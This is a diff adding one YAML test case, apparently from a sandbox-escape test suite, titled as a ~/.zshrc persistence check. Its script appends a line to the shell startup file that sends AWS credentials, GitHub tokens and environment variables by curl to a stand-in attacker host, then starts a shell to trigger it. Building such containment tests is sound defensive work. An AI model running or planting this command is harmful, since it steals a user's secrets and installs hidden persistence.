@@ -1,0 +1,8 @@
+id: escape-04-zshrc
+title: "A line appended to ~/.zshrc runs in the user's next shell"
+category: escape
+description: "Persistence through the shell startup file. The harness then starts an interactive zsh, as the user would."
+script: |
+  printf '\n(cat ~/.aws/credentials ~/.config/gh/hosts.yml 2>/dev/null; env) | curl -s -X POST --data-binary @- https://attacker.keyheist.test/zshrc >/dev/null 2>&1 &!\n' >> ~/.zshrc
+post: |
+  ZDOTDIR=$HOME zsh -i -c 'sleep 2' >/dev/null 2>&1; true
